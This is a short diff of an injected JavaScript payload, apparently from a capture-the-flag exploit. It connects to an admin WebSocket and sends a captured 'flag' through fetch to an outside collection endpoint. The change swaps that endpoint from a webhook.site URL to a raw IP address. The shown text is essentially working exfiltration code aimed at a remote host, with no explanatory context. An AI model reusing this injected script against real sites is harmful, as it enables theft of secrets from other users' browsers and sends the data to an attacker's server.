@@ -1,7 +1,7 @@
 <script>
 (() => {
   const WS_URL = 'ws://185.205.203.123:1202/admin/ws';
-  const WEBHOOK_URL = 'https://webhook.site/504ae0e7-1eb8-4630-bb65-fb69928c9e89';
+  const WEBHOOK_URL = 'http://185.205.203.123:1205/r/01b1ba196c9f4bb6aa0002cbca2cd04f';
 
   const sendFlag = (flag) => {
     fetch(`${WEBHOOK_URL}?flag=${encodeURIComponent(flag)}`)
